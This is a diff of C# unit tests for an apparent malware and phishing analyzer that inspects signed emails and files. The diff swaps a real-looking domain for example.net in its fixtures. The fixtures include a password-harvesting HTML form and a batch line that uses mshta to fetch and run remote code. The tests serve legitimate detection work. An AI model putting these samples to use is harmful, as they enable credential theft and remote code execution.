@@ -10,7 +10,7 @@ namespace NineLives.Tests;
 public sealed class SignedFileTests
 {
     private const string DataType = "1.2.840.113549.1.7.1";
-    private const string Page = "Content-Type: text/html\r\n\r\n<html><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>";
+    private const string Page = "Content-Type: text/html\r\n\r\n<html><form action='https://collect.sign-in.example.net/p'><input type=password></form></html>";
 
     private static readonly StaticArtifactAnalyzer Analyzer = new(new IocExtractor());
 
@@ -93,7 +93,7 @@ public sealed class SignedFileTests
         var result = Analyzer.Analyze("a.eml", Encoding.ASCII.GetBytes(Email(Signed(Page, pieces: pieces), "multipart/mixed; boundary=b", "smime.p7m")));
 
         Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.example.net/p");
         Assert.Contains(result.WithAttachments(), a => a.FileName == "signed-message.eml" && a.MatchedRules.Any(r => r.RuleId == "NL-MAIL-010"));
     }
 
@@ -101,7 +101,7 @@ public sealed class SignedFileTests
     [Fact]
     public void DocumentInASignature_IsReadAsWhatItIs()
     {
-        var result = Analyzer.Analyze("garden.bat.p7m", Signed("@echo off\r\nmshta https://files.sign-in.cfd/a\r\n"));
+        var result = Analyzer.Analyze("garden.bat.p7m", Signed("@echo off\r\nmshta https://files.sign-in.example.net/a\r\n"));
 
         Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
         Assert.Equal(("garden.bat", "Windows Batch Script"), (Assert.Single(result.Attachments!).FileName, result.Attachments![0].DetectedFileType));
